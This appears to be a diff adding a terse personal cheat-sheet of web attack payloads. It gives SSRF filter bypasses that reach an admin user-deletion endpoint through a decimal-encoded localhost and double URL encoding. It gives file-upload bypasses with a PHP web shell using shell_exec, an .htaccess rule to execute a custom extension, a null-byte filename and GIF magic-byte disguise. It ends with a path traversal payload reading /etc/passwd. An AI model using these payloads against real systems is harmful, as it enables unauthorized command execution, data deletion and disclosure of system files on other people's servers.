@@ -1,0 +1,37 @@
+ssrf: 
+	try to find where internal server request is made and play with that 
+
+if blacklist:
+	http://2130706433:30000/v1/%2561dmin
+	http://2130706433:30000/v1/%2561dmin/%2564elete/?userid=23204
+
+if whitelist: append something that will lets us go inside:
+	http://localhost:30000/v1/admin?a=http://api.bodhitree.com:30000/v1/syllabus/
+	http://localhost:30000/v1/admin/delete?userid=23204&a=http://api.bodhitree.com:30000/v1/syllabus/
+	
+
+
+file upload:
+	simply add this in a file a.php
+	<?php
+// Execute the 'id' command and capture the output
+$output = shell_exec('id');
+
+// Display the output
+echo "<pre>$output</pre>";
+?>
+
+	if php is blocked name a.xyz and edit htaccess to allow a.xyz to execute: 
+	.htaccess AddType application/x-httpd-php .xyz
+
+	if only php is whitlisted: shell.php%2500.gif
+	file shell.php: <?php $output = shell_exec('id'); echo '<pre>' . $output . '</pre>'; ?>
+	make this file like gif:
+	cp shell.php shell.php.bak
+	{ printf 'GIF87a'; cat shell.php; } > shell.tmp && mv shell.tmp shell.php
+	Verify header bytes: xxd -l 6 -g 1 shell.php
+
+
+
+path treversal:
+	simply: ../../../../../etc/passwd in form data
